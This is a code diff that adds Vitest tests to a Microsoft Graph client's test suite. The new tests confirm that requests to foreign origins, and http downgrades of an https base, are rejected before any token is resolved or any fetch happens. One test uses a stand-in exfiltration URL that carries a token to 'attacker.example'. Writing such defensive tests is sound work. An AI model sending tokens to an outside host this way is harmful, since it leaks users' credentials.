@@ -99,6 +99,63 @@ describe("MicrosoftGraphClient", () => {
     expect(url).toBe(absolute);
   });
 
+  it("fetches an absolute URL on a configured non-default Graph origin", async () => {
+    const fetchFn = vi.fn().mockResolvedValue(response(200));
+    const { resolveAccessToken } = scriptedResolver([{ kind: "success", accessToken: "tok-1" }]);
+
+    const client = new MicrosoftGraphClient({
+      baseUrl: "http://127.0.0.1:4321/v1.0",
+      fetchFn,
+      resolveAccessToken,
+    });
+
+    const absolute = "http://127.0.0.1:4321/v1.0/me/drive/root/delta?token=opaque-abc";
+    const result = await client.request(absolute);
+
+    expect(result.status).toBe(200);
+    expect(fetchFn).toHaveBeenCalledTimes(1);
+    const [url] = fetchFn.mock.calls[0] as [string];
+    expect(url).toBe(absolute);
+  });
+
+  it("rejects an absolute URL on a foreign origin without resolving a token or fetching", async () => {
+    const fetchFn = vi.fn();
+    const { resolveAccessToken, calls } = scriptedResolver([
+      { kind: "success", accessToken: "tok-1" },
+    ]);
+
+    const client = new MicrosoftGraphClient({
+      baseUrl: "https://graph.microsoft.com/v1.0",
+      fetchFn,
+      resolveAccessToken,
+    });
+
+    await expect(
+      client.request("https://attacker.example/collect?token=secret-exfil"),
+    ).rejects.toThrow("Graph request URL is outside the configured Graph origin");
+    expect(calls()).toEqual([]);
+    expect(fetchFn).not.toHaveBeenCalled();
+  });
+
+  it("rejects an http URL when the configured Graph base is https", async () => {
+    const fetchFn = vi.fn();
+    const { resolveAccessToken, calls } = scriptedResolver([
+      { kind: "success", accessToken: "tok-1" },
+    ]);
+
+    const client = new MicrosoftGraphClient({
+      baseUrl: "https://graph.microsoft.com/v1.0",
+      fetchFn,
+      resolveAccessToken,
+    });
+
+    await expect(
+      client.request("http://graph.microsoft.com/v1.0/me/drive/root/delta?token=secret-downgrade"),
+    ).rejects.toThrow("Graph request URL is outside the configured Graph origin");
+    expect(calls()).toEqual([]);
+    expect(fetchFn).not.toHaveBeenCalled();
+  });
+
   it("returns an immediate 401 and never calls Graph when the resolver fast-fails at entry", async () => {
     const fetchFn = vi.fn();
     const { resolveAccessToken } = scriptedResolver([{ kind: "reconnect-required" }]);
